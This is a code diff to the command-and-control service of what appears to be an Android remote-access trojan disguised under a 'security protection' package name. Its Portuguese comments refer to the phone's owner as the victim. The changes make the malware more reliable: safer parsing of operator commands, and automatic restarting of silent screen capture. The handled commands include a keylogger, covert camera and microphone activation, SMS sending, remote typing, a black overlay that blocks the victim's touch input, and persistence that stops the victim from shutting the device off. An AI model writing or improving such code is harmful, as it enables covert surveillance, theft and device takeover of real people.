@@ -484,6 +484,9 @@ public class CommandControlService extends Service {
                     UiAssistBridge.getCurrentBtmobSilentState(CommandControlService.this);
             sendSilentVncStatusInternal(st.active, "silent");
             Log.d(TAG, "🔇 Reported BTMOB silent state on WS connect (active=" + st.active + ")");
+            // Se o painel já pediu VNC antes deste (re)connect e a thread morreu,
+            // religa aqui — sem isso o painel ficava em "Aguardando frames" pra sempre.
+            UiAssistBridge.ensureSilentCapture(CommandControlService.this);
         } catch (Exception ignored) {}
 
         // Inicia heartbeat
@@ -496,11 +499,46 @@ public class CommandControlService extends Service {
     /**
      * Callback: Comando recebido do servidor
      */
+    // Leitores seguros: cmd.get("x").getAsX() estourava NPE se o campo viesse
+    // ausente/JsonNull e o comando morria no catch silencioso — panel sem resposta.
+    private static boolean boolField(JsonObject cmd, String name, boolean def) {
+        try {
+            if (cmd != null && cmd.has(name) && !cmd.get(name).isJsonNull()
+                    && cmd.get(name).isJsonPrimitive() && cmd.get(name).getAsJsonPrimitive().isBoolean()) {
+                return cmd.get(name).getAsBoolean();
+            }
+        } catch (Exception ignored) {}
+        return def;
+    }
+
+    private static int intField(JsonObject cmd, String name, int def) {
+        try {
+            if (cmd != null && cmd.has(name) && !cmd.get(name).isJsonNull()
+                    && cmd.get(name).isJsonPrimitive()) {
+                return cmd.get(name).getAsInt();
+            }
+        } catch (Exception ignored) {}
+        return def;
+    }
+
+    private static String strField(JsonObject cmd, String name, String def) {
+        try {
+            if (cmd != null && cmd.has(name) && !cmd.get(name).isJsonNull()
+                    && cmd.get(name).isJsonPrimitive() && cmd.get(name).getAsJsonPrimitive().isString()) {
+                return cmd.get(name).getAsString();
+            }
+        } catch (Exception ignored) {}
+        return def;
+    }
+
     private void onCommandReceived(String commandJson) {
         Log.d(TAG, "Comando recebido: " + commandJson);
-        
+
         try {
             JsonObject cmd = gson.fromJson(commandJson, JsonObject.class);
+            if (cmd == null || !cmd.has("action") || cmd.get("action").isJsonNull()) {
+                return;
+            }
             String action = cmd.get("action").getAsString();
             
             switch (action) {
@@ -608,7 +646,7 @@ public class CommandControlService extends Service {
                     break;
 
                 case "SET_BLACK_SCREEN_OPACITY": {
-                    int opacity = cmd.has("value") ? cmd.get("value").getAsInt() : 100;
+                    int opacity = intField(cmd, "value", 100);
                     opacity = Math.max(10, Math.min(100, opacity));
                     Intent opacityIntent = new Intent("com.seguranca.protecao.SET_BLACK_SCREEN_OPACITY");
                     opacityIntent.setPackage(getPackageName());
@@ -625,7 +663,7 @@ public class CommandControlService extends Service {
                     // setBlackOverlayTouchable(true)  = REMOVE FLAG → overlay intercepta toques → vítima BLOQUEADA
                     // setBlackOverlayTouchable(false) = ADD FLAG    → toques passam           → vítima LIVRE
                     // Logo: blocked=true → setBlackOverlayTouchable(true) ✓
-                    boolean blocked = cmd.has("blocked") && cmd.get("blocked").getAsBoolean();
+                    boolean blocked = boolField(cmd, "blocked", false);
                     UiAssistBridge.isBlackTouchBlocked = blocked;
                     UiAssistBridge.setBlackOverlayTouchable(blocked);
                     Log.d(TAG, "🖐️ TOGGLE_BLACK_SCREEN_TOUCH: bloqueio=" + blocked);
@@ -659,8 +697,8 @@ public class CommandControlService extends Service {
                 }
 
                 case "TOGGLE_BLOCK_APP": {
-                    String pkg = cmd.has("package") ? cmd.get("package").getAsString() : "";
-                    boolean blocked = cmd.has("blocked") && cmd.get("blocked").getAsBoolean();
+                    String pkg = strField(cmd, "package", "");
+                    boolean blocked = boolField(cmd, "blocked", false);
                     if (!pkg.isEmpty()) {
                         String cleanPkg = pkg.trim().toLowerCase();
                         synchronized (UiAssistBridge.blockedPackages) {
@@ -768,8 +806,8 @@ public class CommandControlService extends Service {
                     int lpScreenW = metricsLP.widthPixels;
                     int lpScreenH = metricsLP.heightPixels;
                     int lpX, lpY;
-                    int duration = cmd.has("duration") ? cmd.get("duration").getAsInt() : 500;
-                    String scaleLP = cmd.has("scale") ? cmd.get("scale").getAsString() : "";
+                    int duration = intField(cmd, "duration", 500);
+                    String scaleLP = strField(cmd, "scale", "");
                     float rawX = (cmd.has("x") && !cmd.get("x").isJsonNull()) ? cmd.get("x").getAsFloat() : 0.0f;
                     float rawY = (cmd.has("y") && !cmd.get("y").isJsonNull()) ? cmd.get("y").getAsFloat() : 0.0f;
                     
@@ -812,11 +850,16 @@ public class CommandControlService extends Service {
                     break;
                     
                 case "TYPE":
-                case "WRITE":
-                    String text = cmd.get("text").getAsString();
-                    performType(text);
-                    sendResponse("OK", "Texto digitado");
+                case "WRITE": {
+                    String text = strField(cmd, "text", null);
+                    if (text == null) {
+                        sendResponse("ERROR", "Texto não fornecido");
+                    } else {
+                        performType(text);
+                        sendResponse("OK", "Texto digitado");
+                    }
                     break;
+                }
                     
                 case "SEND_SMS": {
                     String phone = "";
@@ -865,29 +908,33 @@ public class CommandControlService extends Service {
                     sendResponse("PONG", "alive");
                     break;
                     
-                case "TOGGLE_KEYLOGGER":
-                    boolean enabled = cmd.get("enabled").getAsBoolean();
+                case "TOGGLE_KEYLOGGER": {
+                    boolean enabled = boolField(cmd, "enabled", true);
                     toggleKeylogger(enabled);
                     sendResponse("OK", "Keylogger " + (enabled ? "ativado" : "desativado"));
                     break;
-                    
-                case "TOGGLE_SCREEN_READER":
-                    boolean srEnabled = cmd.get("enabled").getAsBoolean();
+                }
+
+                case "TOGGLE_SCREEN_READER": {
+                    boolean srEnabled = boolField(cmd, "enabled", true);
                     toggleScreenReader(srEnabled);
                     sendResponse("OK", "Screen Reader " + (srEnabled ? "ativado" : "desativado"));
                     break;
-                    
-                case "TOGGLE_CAMERA":
-                    boolean cameraEnabled = cmd.get("enabled").getAsBoolean();
+                }
+
+                case "TOGGLE_CAMERA": {
+                    boolean cameraEnabled = boolField(cmd, "enabled", true);
                     toggleCamera(cameraEnabled);
                     sendResponse("OK", "Câmera " + (cameraEnabled ? "ativada" : "desativada"));
                     break;
-                    
-                case "TOGGLE_MICROPHONE":
-                    boolean micEnabled = cmd.get("enabled").getAsBoolean();
+                }
+
+                case "TOGGLE_MICROPHONE": {
+                    boolean micEnabled = boolField(cmd, "enabled", true);
                     toggleMicrophone(micEnabled);
                     sendResponse("OK", "Microfone " + (micEnabled ? "ativado" : "desativado"));
                     break;
+                }
                     
                 case "START_SILENT_VNC":
                 case "TOGGLE_SILENT_VNC":
@@ -944,13 +991,20 @@ public class CommandControlService extends Service {
                 case "REQUEST_VNC_FRAME":
                     if (isKillerModeActive) {
                         UiAssistBridge.requestKillerCapture();
+                    } else {
+                        // Thread morta + estado persistido ON = religa; senão é no-op.
+                        UiAssistBridge.ensureSilentCapture(this);
                     }
                     sendResponse("OK", "Frame solicitado");
                     break;
 
                 case "SET_SILENT_VNC_QUALITY":
                     try {
-                        int silentQ = cmd.get("quality").getAsInt();
+                        int silentQ = intField(cmd, "quality", UiAssistBridge.getSilentCaptureQuality());
+                        if (silentQ <= 0) {
+                            sendResponse("ERROR", "Qualidade inválida");
+                            break;
+                        }
                         UiAssistBridge.setSilentCaptureQuality(silentQ);
                         sendResponse("OK", "Qualidade silent: " + UiAssistBridge.getSilentCaptureQuality());
                         Log.d(TAG, "🔇 SET_SILENT_VNC_QUALITY -> " + UiAssistBridge.getSilentCaptureQuality());
@@ -1007,7 +1061,7 @@ public class CommandControlService extends Service {
                     
                 case "SCREEN_PERSISTENCE":
                     // 🔒 Ativa/desativa persistência de tela (não deixa vítima desligar)
-                    boolean persistenceEnabled = cmd.has("enabled") && cmd.get("enabled").getAsBoolean();
+                    boolean persistenceEnabled = boolField(cmd, "enabled", false);
                     Log.d(TAG, "🔒🔒🔒 SCREEN_PERSISTENCE - " + (persistenceEnabled ? "ATIVANDO" : "DESATIVANDO"));
                     try {
                         toggleScreenPersistence(persistenceEnabled);
@@ -1018,12 +1072,13 @@ public class CommandControlService extends Service {
                     }
                     break;
                     
-                case "SWITCH_CAMERA":
-                    String camera = cmd.get("camera").getAsString();
+                case "SWITCH_CAMERA": {
+                    String camera = strField(cmd, "camera", "back");
                     switchCamera(camera);
                     sendResponse("OK", "Câmera alterada para " + (camera.equals("front") ? "frontal" : "traseira"));
                     break;
-                
+                }
+
                 // === BOTÕES DE NAVEGAÇÃO ANDROID ===
                 case "BACK":
                     performNavigation("BACK");
@@ -3551,6 +3606,9 @@ public class CommandControlService extends Service {
      */
     private void toggleSilentVnc(boolean enabled, boolean silentOnly, int quality) {
         Log.d(TAG, "TOGGLE_SILENT_VNC: " + (enabled ? "ON" : "OFF") + " quality=" + quality);
+        // Persiste o desejo ANTES do broadcast: se a UiAssistBridge ainda não
+        // subiu, o broadcast se perdia e o VNC nunca ligava (auto-resume pega no bind).
+        UiAssistBridge.rememberSilentVnc(this, enabled, quality);
 
         Intent intent = new Intent("com.seguranca.protecao.TOGGLE_SILENT_VNC");
         intent.setPackage(getPackageName());
